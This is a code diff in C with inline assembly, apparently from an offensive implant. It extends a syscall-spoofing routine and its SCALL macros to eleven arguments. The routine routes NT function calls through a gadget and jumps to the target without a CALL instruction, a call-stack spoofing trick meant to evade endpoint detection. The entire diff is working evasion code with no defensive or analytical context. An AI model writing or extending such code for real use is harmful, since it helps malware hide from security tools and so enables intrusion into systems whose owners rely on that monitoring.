@@ -99,6 +99,8 @@ static void spoof_syscall(void)
         "mov  [rsp + 0x48], r11        \n" /* a9                         */
         "mov  r11, [rsp + 0x68]        \n"
         "mov  [rsp + 0x50], r11        \n" /* a10                        */
+        "mov  r11, [rsp + 0x70]        \n"
+        "mov  [rsp + 0x58], r11        \n" /* a11 (benign nop for <11)   */
         "jmp  r10                       \n" /* -> target (no CALL)        */
         ".att_syntax prefix             \n"
     );
@@ -167,6 +169,19 @@ typedef NTSTATUS (*fn_spoof_t)(
         (ULONG_PTR)(a3),(ULONG_PTR)(a4),(ULONG_PTR)(a5),(ULONG_PTR)(a6), \
         (ULONG_PTR)(a7),(ULONG_PTR)(a8),(ULONG_PTR)(a9),(ULONG_PTR)(a10))
 
+/* 13-parameter type for SCALL11 (gadget + target + 11 actual args). */
+typedef NTSTATUS (*fn_spoof_13_t)(
+    PVOID, PVOID, ULONG_PTR, ULONG_PTR, ULONG_PTR,
+    ULONG_PTR, ULONG_PTR, ULONG_PTR, ULONG_PTR,
+    ULONG_PTR, ULONG_PTR, ULONG_PTR, ULONG_PTR);
+
+#define SCALL11(fn, a1,a2,a3,a4,a5,a6,a7,a8,a9,a10,a11) \
+    (NTSTATUS)((fn_spoof_13_t)spoof_syscall)( \
+        g_spoof_gadget,(PVOID)(fn),(ULONG_PTR)(a1),(ULONG_PTR)(a2), \
+        (ULONG_PTR)(a3),(ULONG_PTR)(a4),(ULONG_PTR)(a5),(ULONG_PTR)(a6), \
+        (ULONG_PTR)(a7),(ULONG_PTR)(a8),(ULONG_PTR)(a9),(ULONG_PTR)(a10), \
+        (ULONG_PTR)(a11))
+
 /* ------------------------------------------------------------------ */
 #else  /* TEST mode or x86: direct calls, no spoofing. */
 /* ------------------------------------------------------------------ */
@@ -182,6 +197,7 @@ typedef NTSTATUS (*fn_spoof_t)(
 #define SCALL8(fn, a1,a2,a3,a4,a5,a6,a7,a8)              fn(a1,a2,a3,a4,a5,a6,a7,a8)
 #define SCALL9(fn, a1,a2,a3,a4,a5,a6,a7,a8,a9)           fn(a1,a2,a3,a4,a5,a6,a7,a8,a9)
 #define SCALL10(fn, a1,a2,a3,a4,a5,a6,a7,a8,a9,a10)      fn(a1,a2,a3,a4,a5,a6,a7,a8,a9,a10)
+#define SCALL11(fn, a1,a2,a3,a4,a5,a6,a7,a8,a9,a10,a11) fn(a1,a2,a3,a4,a5,a6,a7,a8,a9,a10,a11)
 
 /* ------------------------------------------------------------------ */
 #endif
